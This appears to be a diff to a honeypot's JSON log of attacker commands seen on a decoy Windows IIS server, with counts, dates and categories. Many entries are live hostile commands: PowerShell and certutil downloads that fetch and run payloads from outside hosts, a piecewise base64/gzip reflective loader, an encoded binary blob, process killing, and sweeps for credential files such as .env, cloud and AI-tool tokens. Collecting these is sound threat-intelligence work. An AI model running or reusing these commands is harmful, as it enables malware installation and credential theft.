@@ -5815,7 +5815,7 @@
     {
       "command": "%windir%\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoP -C \"try{[Net.ServicePointManager]::SecurityProtocol=3072}catch{};function D($p){$r=[Net.WebRequest]::Create($p);$r.UserAgent='Mozilla/5.0';$r.Proxy=$null;$r.AutomaticDecompression=3;(New-Object IO.StreamReader($r.GetResponse().GetResponseStream())).ReadToEnd()};$t=D('https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1');\u0026 ([scriptblock]::Create($t)) c05 v4.showopenai.com 443 \u003choneypot\u003e_443 https://sync.showopenai.com \u003choneypot\u003e:443",
       "category": "download",
-      "times_seen": 363,
+      "times_seen": 367,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-27",
@@ -5824,7 +5824,7 @@
     {
       "command": "taskkill /F /IM powershell.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM pinetsvc.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM inetsvc.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM px.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM runtime-guard.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM PcaSvcdu6o.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM SyncHost.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM iis.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM mshta.exe \u003enul 2\u003e\u00261 \u0026 taskkill /F /IM wscript.exe \u003enul 2\u003e\u00261",
       "category": "execution",
-      "times_seen": 248,
+      "times_seen": 253,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-27",
@@ -5842,7 +5842,7 @@
     {
       "command": "cd /d \"%TEMP%\" \u0026 %SystemRoot%\\System32\\wbem\\wmic.exe process where \"name='cmd.exe'\" get processid,commandline /format:csv \u003e %TEMP%\\cp.txt 2\u003enul",
       "category": "discovery",
-      "times_seen": 184,
+      "times_seen": 191,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-27",
@@ -6067,7 +6067,7 @@
     {
       "command": "cd /d \"%TEMP%\" \u0026 %SystemRoot%\\System32\\wbem\\wmic.exe process where \"name='cmd.exe'\" get processid,commandline /format:csv \u003e %TEMP%\\sw.txt 2\u003e\u00261",
       "category": "discovery",
-      "times_seen": 149,
+      "times_seen": 155,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-27",
@@ -6175,9 +6175,18 @@
     {
       "command": "powershell -nop -w hidden -c \"Start-Process -FilePath 'C:\\Windows\\Temp\\SyncHost.exe' -WindowStyle Hidden\"",
       "category": "other",
-      "times_seen": 58,
+      "times_seen": 60,
       "distinct_sources": 7,
       "first_seen": "2026-12-17",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "whoami",
+      "category": "discovery",
+      "times_seen": 52,
+      "distinct_sources": 19,
+      "first_seen": "2026-12-14",
       "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
@@ -6218,15 +6227,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "whoami",
-      "category": "discovery",
-      "times_seen": 49,
-      "distinct_sources": 19,
-      "first_seen": "2026-12-14",
-      "last_seen": "2026-12-27",
-      "answered_by": "canned"
-    },
-    {
       "command": "%TEMP%\\w.cmd",
       "category": "other",
       "times_seen": 48,
@@ -6256,7 +6256,7 @@
     {
       "command": "wmic process get name,commandline /format:list \u003e \"%TEMP%\\pg_cl.txt\" 2\u003e\u00261",
       "category": "discovery",
-      "times_seen": 38,
+      "times_seen": 39,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-27",
@@ -6265,7 +6265,7 @@
     {
       "command": "wmic process where \"name='cmd.exe' and commandline like '%w%.cmd%'\" call terminate \u003enul 2\u003e\u00261",
       "category": "discovery",
-      "times_seen": 38,
+      "times_seen": 39,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
       "last_seen": "2026-12-27",
@@ -13049,6 +13049,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "certutil -urlcache -split -f http://212.33.201.61/images/SyncHost.exe C:\\Windows\\Temp\\SyncHost.exe",
+      "category": "download",
+      "times_seen": 14,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA==\u003e\u003eC:\\Windows\\Temp\\u.b64",
       "category": "other",
       "times_seen": 14,
@@ -13109,15 +13118,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-24",
-      "answered_by": "canned"
-    },
-    {
-      "command": "certutil -urlcache -split -f http://212.33.201.61/images/SyncHost.exe C:\\Windows\\Temp\\SyncHost.exe",
-      "category": "download",
-      "times_seen": 12,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-27",
-      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -13265,6 +13265,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo CLR",
+      "category": "other",
+      "times_seen": 10,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "(c\"e\"\"r\"\"t\"\"u\"\"t\"\"i\"\"l\" -\"u\"\"r\"\"l\"\"c\"\"a\"\"c\"\"h\"\"e\" -split -f https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/Chrome-2.exe \"C:\\Windows\\Temp\\Chrome-2.exe\" \u0026\u0026 cd /d \"C:\\Windows\\Temp\" \u0026\u0026 start \"\" /b \"Chrome-2.exe\" -start -c \"mkdir -p /tmp/system \u0026\u0026 cd /tmp/system \u0026\u0026 (command -v curl \u003e/dev/null 2\u003e\u00261 \u0026\u0026 curl -fL --retry 5 --connect-timeout 15 --max-time 300 -o lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake || wget -t 5 -T 30 -O lake https://alphaprod.s3.amazonaws.com/AWS/100__destined_for_your_love_936022961/lake) \u0026\u0026 test -s lake \u0026\u0026 chmod 700 lake \u0026\u0026 exec sh ./lake\" \u003eNUL",
       "category": "download",
       "times_seen": 9,
@@ -13391,6 +13400,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "hostname",
+      "category": "discovery",
+      "times_seen": 8,
+      "distinct_sources": 3,
+      "first_seen": "2026-12-19",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell -command \"gc \"C:\\Windows\\Temp\\_nmslist.txt\" | select -skip 0 -first 250\"",
       "category": "other",
       "times_seen": 8,
@@ -13414,15 +13432,6 @@
       "times_seen": 8,
       "distinct_sources": 1,
       "first_seen": "2026-12-23",
-      "last_seen": "2026-12-23",
-      "answered_by": "canned"
-    },
-    {
-      "command": "hostname",
-      "category": "discovery",
-      "times_seen": 7,
-      "distinct_sources": 3,
-      "first_seen": "2026-12-19",
       "last_seen": "2026-12-23",
       "answered_by": "canned"
     },
@@ -13526,6 +13535,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo $b=[Convert]::FromBase64String((Get-Content -Raw 'C:\\inetpub\\wwwroot\\g.b64'))",
+      "category": "other",
+      "times_seen": 6,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "if exist \"C:\\Windows\\Temp\\8d596b71.exe\" (echo DL_OK) else (echo DL_FAIL)",
       "category": "other",
       "times_seen": 6,
@@ -13582,6 +13600,15 @@
     {
       "command": "dir C:\\Windows\\Temp\\gp.exe",
       "category": "discovery",
+      "times_seen": 5,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $o=New-Object System.IO.MemoryStream",
+      "category": "other",
       "times_seen": 5,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
@@ -14090,6 +14117,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $ms=[System.IO.MemoryStream]::new($b)",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -15134,6 +15170,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\zd7.txt",
+      "category": "other",
+      "times_seen": 4,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -16505,6 +16550,51 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo $buf=New-Object byte[] 65536",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $gz=New-Object System.IO.Compression.GZipStream -ArgumentList @($ms,[System.IO.Compression.CompressionMode]::Decompress)",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $gz=[System.IO.Compression.GZipStream]::new($ms,[System.IO.Compression.CompressionMode]::Decompress)",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $ms=New-Object System.IO.MemoryStream -ArgumentList @(,$b)",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $n=$gz.Read($buf,0,65536)",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo /Ac2AFkF/Ac2AM0C/Ac2ANQF/Ac2ALcF/Ac2APgE/Ac2ANcC/Ac2AN8F/Ac2AD8G/Ac2AMkJ/Ac2AJIM/Ac2AKsM/Ac2ACIK/Ac2AKEM/Ac2AIYM/Ac2AB0G/Ac2AIEE/Ac2ADAG/Ac2AJcE/Ac2AGEM/Ac2AEYM/Ac2APED/Ac2AAUE/Ac2AAUO/AcWAPUJgQgGBvgOOAhWgFIJaghWgEEBaghWgI8KaghWgOcIaghWgAk",
       "category": "other",
       "times_seen": 3,
@@ -16964,6 +17054,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "echo try {",
+      "category": "other",
+      "times_seen": 3,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "echo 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 …",
       "category": "other",
       "times_seen": 3,
@@ -17151,6 +17250,15 @@
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26",
       "answered_by": "llm"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w1a5b9.cmd\"",
+      "category": "execution",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
     },
     {
       "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\w1a806.cmd\"",
@@ -17538,6 +17646,15 @@
       "first_seen": "2026-12-26",
       "last_seen": "2026-12-26",
       "answered_by": "llm"
+    },
+    {
+      "command": "%SystemRoot%\\System32\\wbem\\wmic.exe process call create \"cmd.exe /c %TEMP%\\wf8495.cmd\"",
+      "category": "execution",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
     },
     {
       "command": "(%windir%\\system32\\inetsrv\\appcmd.exe list site \u0026\u0026 %windir%\\system32\\inetsrv\\appcmd.exe list vdir) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
@@ -21650,6 +21767,24 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for %r in (\"C:\\inetpub\" \"D:\\inetpub\" \"E:\\inetpub\" \"C:\\wwwroot\" \"D:\\wwwroot\" \"C:\\sites\" \"D:\\sites\" \"C:\\www\" \"D:\\www\" \"C:\\web\" \"D:\\web\" \"C:\\home\" \"C:\\vhosts\" \"D:\\vhosts\" \"C:\\WebSites\") do @dir /s /b /a-d \"%~r\\web.config\" \"%~r\\appsettings*.json\" \"%~r\\.env*\" \"%~r\\*.env\" \"%~r\\connectionStrings*.config\" 2\u003enul) \u0026 echo ==APPHOSTCFG== \u0026 echo %SystemRoot%\\System32\\inetsrv\\config\\applicationHost.config",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for %r in (\"C:\\inetpub\\wwwroot\") do @dir /s /b /a-d \"%~r\\web.config\" \"%~r\\appsettings*.json\" \"%~r\\.env*\" \"%~r\\*.env\" \"%~r\\connectionStrings*.config\" 2\u003enul) \u0026 echo ==APPHOSTCFG== \u0026 echo %SystemRoot%\\System32\\inetsrv\\config\\applicationHost.config",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -55772,6 +55907,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "del /q C:\\inetpub\\wwwroot\\zd7.txt",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "dir C:\\inetpub\\wwwroot\\wtest.txt",
       "category": "discovery",
       "times_seen": 2,
@@ -55783,6 +55927,87 @@
     {
       "command": "dir C:\\inetpub\\wwwroot\\wtest2.txt",
       "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $a=[Reflection.Assembly]::Load($o.ToArray())",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $gz.CopyTo($o)",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $log='C:\\inetpub\\wwwroot\\zd7.txt'",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $r.ReadWriteTimeout=6000",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $r.Timeout=6000",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $r=[Net.WebRequest]::Create('http://102.90.7.29:18088/t.b64')",
+      "category": "download",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $resp=$r.GetResponse()",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $s=$sr.ReadToEnd()",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo $sr=New-Object IO.StreamReader($resp.GetResponseStream())",
+      "category": "other",
       "times_seen": 2,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
@@ -57695,6 +57920,33 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ====",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ==HOST== \u0026 hostname \u0026 echo ==USER== \u0026 whoami \u0026 echo ==TEMP== \u0026 echo %TEMP% \u0026 echo ==ENV== \u0026 set \u0026 echo ==VDIR== \u0026 %SystemRoot%\\System32\\inetsrv\\appcmd.exe list vdir 2\u003e\u00261",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo ==USERS== \u0026 for /d %u in (\"C:\\Users\\*\") do @(if exist \"%~u\\web.config\" echo \"%~u\\web.config\" \u0026 if exist \"%~u\\appsettings.json\" echo \"%~u\\appsettings.json\" \u0026 if exist \"%~u\\appsettings.Production.json\" echo \"%~u\\appsettings.Production.json\" \u0026 if exist \"%~u\\appsettings.Development.json\" echo \"%~u\\appsettings.Development.json\" \u0026 if exist \"%~u\\.env\" echo \"%~u\\.env\" \u0026 if exist \"%~u\\.git-credentials\" echo \"%~u\\.git-credentials\" \u0026 if exist \"%~u\\.npmrc\" echo \"%~u\\.npmrc\" \u0026 if exist \"%~u\\.aws\\credentials\" echo \"%~u\\.aws\\credentials\" \u0026 if exist \"%~u\\.claude\\.credentials.json\" echo \"%~u\\.claude\\.credentials.json\" \u0026 if exist \"%~u\\.codex\\auth.json\" echo \"%~u\\.codex\\auth.json\" \u0026 if exist \"%~u\\.docker\\config.json\" echo \"%~u\\.docker\\config.json\" \u0026 if exist \"%~u\\.kube\\config\" echo \"%~u\\.kube\\config\" \u0026 if exist \"%~u\\.config\\gcloud\\application_default_credentials.json\" echo \"%~u\\.config\\gcloud\\application_default_credentials.json\" \u0026 if exist \"%~u\\AppData\\Roaming\\gcloud\\application_default_credentials.json\" echo",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -64787,6 +65039,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-26",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo NEMESIIS_OK",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -74159,6 +74420,51 @@
       "answered_by": "canned"
     },
     {
+      "command": "powershell -nop -ExecutionPolicy Bypass -File C:\\inetpub\\wwwroot\\z10.ps1",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -ExecutionPolicy Bypass -File C:\\inetpub\\wwwroot\\z11.ps1",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -ExecutionPolicy Bypass -File C:\\inetpub\\wwwroot\\z2.ps1",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -ExecutionPolicy Bypass -File C:\\inetpub\\wwwroot\\z5.ps1",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "powershell -nop -ExecutionPolicy Bypass -File C:\\inetpub\\wwwroot\\z9.ps1",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "powershell -nop -c \"$o=@();foreach($f in @('C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config','C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\machine.config','C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\Config\\machine.config')){if(Test-Path $f){$o+=('#FILE'+$f);$o+=[IO.File]::ReadAllText($f)}};$dr=(gdr -PSProvider FileSystem).Name|sort -Unique;foreach($d in $dr){if($d -ne 'C'){if(Test-Path ($d+':\\')){gci ($d+':\\') -Recurse -Include *.config,*.env,*.json,*.xml,*.ini -EA 0|select -First 60|%{$o+=('#FILE'+$_.FullName);try{$o+=[IO.File]::ReadAllText($_.FullName)}catch{}}}}};foreach($r in @('C:\\inetpub','C:\\wwwroot','C:\\sites','C:\\Users','C:\\ProgramData')){if(Test-Path $r){gci $r -Recurse -Include *.config,*.env,*.json,*.xml,*.ini -EA 0|select -First",
       "category": "credential access",
       "times_seen": 2,
@@ -74663,7 +74969,34 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 10532 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /f /im w0bc54.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /f /im w267f1.exe \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /f /im w7736f.exe \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -74696,6 +75029,33 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-24",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type \"%APP_POOL_CONFIG%\"",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type \"C:\\Windows\\System32\\inetsrv\\config\\applicationHost.config\"",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "type C:\\inetpub\\wwwroot\\zo2.txt",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-27",
+      "last_seen": "2026-12-27",
       "answered_by": "canned"
     },
     {
@@ -74924,6 +75284,15 @@
       "answered_by": "llm"
     },
     {
